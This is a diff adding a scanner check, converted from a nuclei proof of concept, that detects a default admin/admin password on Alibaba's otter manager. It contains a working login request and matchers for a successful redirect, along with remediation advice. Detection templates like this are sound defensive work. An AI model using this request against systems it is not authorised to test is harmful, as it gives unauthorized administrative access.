@@ -1,0 +1,72 @@
+Id:
+VulnIde: 'vuln-Tss-11087'
+Name: '阿里巴巴otter manager分布式数据库同步系统默认口令漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/login.htm'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      action=user_action&event_submit_do_login=1&_fm.l._0.n=admin&_fm.l._0.p=admin
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      302
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: header
+    Condition: contains
+    Content: |-
+      Location: https?:/(?:/[^/\s]+)+/channel_list.htm
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】阿里巴巴otter manager分布式数据库同步系统默认口令漏洞
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-23449），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-23449）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=123449
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 阿里巴巴otter manager分布式数据库同步系统默认口令漏洞
+    Description: |
+      【语料描述】阿里巴巴otter manager分布式数据库同步系统默认口令漏洞
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-23449），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-23449）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-23449)
+    Description: |
+      [Corpus] 阿里巴巴otter manager分布式数据库同步系统默认口令漏洞 (xsssql aid-23449). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: .
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
